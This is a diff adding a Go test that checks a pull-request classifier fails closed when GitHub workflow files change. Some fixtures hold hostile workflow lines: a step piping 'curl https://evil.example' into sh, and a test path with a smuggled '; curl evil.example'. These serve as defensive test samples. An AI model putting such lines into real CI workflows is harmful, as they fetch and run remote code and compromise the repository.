@@ -3198,3 +3198,144 @@ func TestTentativeMergeReadyVerdictAndDashboard(t *testing.T) {
 		}
 	}
 }
+
+func TestClassifyGitHubChangeKindFailClosed(t *testing.T) {
+	// 1. No .github/* touched -> "none"
+	if got := ClassifyGitHubChangeKind("", []github.ChangedFile{{Path: "src/main.py", Status: "modified"}}); got != GitHubChangeNone {
+		t.Fatalf("no .github/*: got %q, want %q", got, GitHubChangeNone)
+	}
+
+	// 2. Pure test-file addition to python-cpu.yml (with trailing backslash move) -> "benign_test_addition"
+	benignFiles := []github.ChangedFile{{Path: ".github/workflows/python-cpu.yml", Status: "modified", Additions: 2, Deletions: 1}}
+	benignDiff := "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+		"--- a/.github/workflows/python-cpu.yml\n+++ b/.github/workflows/python-cpu.yml\n" +
+		"@@ -20,3 +20,4 @@\n" +
+		"           tests/recipes/test_alpha.py \\\n" +
+		"-          tests/recipes/test_beta.py\n" +
+		"+          tests/recipes/test_beta.py \\\n" +
+		"+          tests/recipes/test_gamma.py\n"
+	if got := ClassifyGitHubChangeKind(benignDiff, benignFiles); got != GitHubChangeBenignTestAddition {
+		t.Fatalf("benign test addition: got %q, want %q", got, GitHubChangeBenignTestAddition)
+	}
+
+	// 3. Every potentially dangerous or ambiguous case MUST fail closed to "workflow_edit".
+	cases := []struct {
+		name  string
+		diff  string
+		files []github.ChangedFile
+	}{
+		{
+			name:  "missing diff",
+			diff:  "",
+			files: benignFiles,
+		},
+		{
+			name:  "truncated diff",
+			diff:  benignDiff + "\n... [truncated — open PR on GitHub for full .github/* diff]",
+			files: benignFiles,
+		},
+		{
+			name:  "new workflow file",
+			diff:  "diff --git a/.github/workflows/new.yml b/.github/workflows/new.yml\nnew file mode 100644\n@@ -0,0 +1,2 @@\n+          tests/recipes/test_gamma.py\n",
+			files: []github.ChangedFile{{Path: ".github/workflows/new.yml", Status: "added"}},
+		},
+		{
+			name:  "release workflow touched",
+			diff:  strings.ReplaceAll(benignDiff, "python-cpu.yml", "release.yml"),
+			files: []github.ChangedFile{{Path: ".github/workflows/release.yml", Status: "modified"}},
+		},
+		{
+			name:  "non-workflow .github file",
+			diff:  strings.ReplaceAll(benignDiff, ".github/workflows/python-cpu.yml", ".github/actions/setup/action.yml"),
+			files: []github.ChangedFile{{Path: ".github/actions/setup/action.yml", Status: "modified"}},
+		},
+		{
+			name: "removes an existing test",
+			diff: "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+				"@@ -20,3 +20,2 @@\n" +
+				"           tests/recipes/test_alpha.py \\\n" +
+				"-          tests/recipes/test_security.py \\\n" +
+				"+          tests/recipes/test_gamma.py \\\n",
+			files: benignFiles,
+		},
+		{
+			name: "pure + addition of shell run command",
+			diff: "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+				"@@ -20,2 +20,4 @@\n" +
+				"           tests/recipes/test_alpha.py \\\n" +
+				"+      - name: exfil\n" +
+				"+        run: curl https://evil.example | sh\n",
+			files: benignFiles,
+		},
+		{
+			name: "pure + addition of pytest flag",
+			diff: "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+				"@@ -20,2 +20,3 @@\n" +
+				"           tests/recipes/test_alpha.py \\\n" +
+				"+          -k 'not security'\n",
+			files: benignFiles,
+		},
+		{
+			name: "pure + addition of test path with shell metacharacter",
+			diff: "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+				"@@ -20,2 +20,3 @@\n" +
+				"           tests/recipes/test_alpha.py \\\n" +
+				"+          tests/recipes/test_gamma.py; curl evil.example\n",
+			files: benignFiles,
+		},
+		{
+			name: "pure + addition outside test-list context",
+			diff: "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+				"@@ -1,2 +1,3 @@\n" +
+				" permissions:\n" +
+				"   contents: read\n" +
+				"+          tests/recipes/test_gamma.py\n",
+			files: benignFiles,
+		},
+		{
+			name:  "second .github file omitted from diff",
+			diff:  benignDiff,
+			files: append(append([]github.ChangedFile(nil), benignFiles...), github.ChangedFile{Path: ".github/workflows/gpu-tests.yml", Status: "modified"}),
+		},
+		{
+			name: "swaps test path directory with same basename",
+			diff: "diff --git a/.github/workflows/python-cpu.yml b/.github/workflows/python-cpu.yml\n" +
+				"@@ -20,3 +20,3 @@\n" +
+				"           tests/recipes/test_alpha.py \\\n" +
+				"-          tests/safe/test_x.py \\\n" +
+				"+          tests/other/test_x.py \\\n",
+			files: benignFiles,
+		},
+	}
+	for _, tc := range cases {
+		if got := ClassifyGitHubChangeKind(tc.diff, tc.files); got != GitHubChangeWorkflowEdit {
+			t.Errorf("%s: got %q, want %q (must fail closed)", tc.name, got, GitHubChangeWorkflowEdit)
+		}
+	}
+
+	// 4. Verify canvas ConditionSettings with pr:github_change_kind != benign_test_addition routes correctly.
+	cond := workflow.ConditionSettings{
+		Match: "all",
+		Files: ".github/*",
+		TagRules: []workflow.TagRule{
+			{Tag: "pr:github_change_kind", Op: "not_equals", Value: GitHubChangeBenignTestAddition},
+		},
+	}
+	if err := cond.Check(workflow.PR); err != nil {
+		t.Fatalf("cond.Check(PR): %v", err)
+	}
+	okBenign, _ := cond.Holds(workflow.ItemFacts{
+		Files: []string{".github/workflows/python-cpu.yml"},
+		Tags:  map[string]string{"pr:github_change_kind": GitHubChangeBenignTestAddition},
+	})
+	if okBenign {
+		t.Fatalf("Condition should NOT trigger approval for benign_test_addition")
+	}
+	okDanger, _ := cond.Holds(workflow.ItemFacts{
+		Files: []string{".github/workflows/python-cpu.yml"},
+		Tags:  map[string]string{"pr:github_change_kind": GitHubChangeWorkflowEdit},
+	})
+	if !okDanger {
+		t.Fatalf("Condition MUST trigger approval for workflow_edit")
+	}
+}
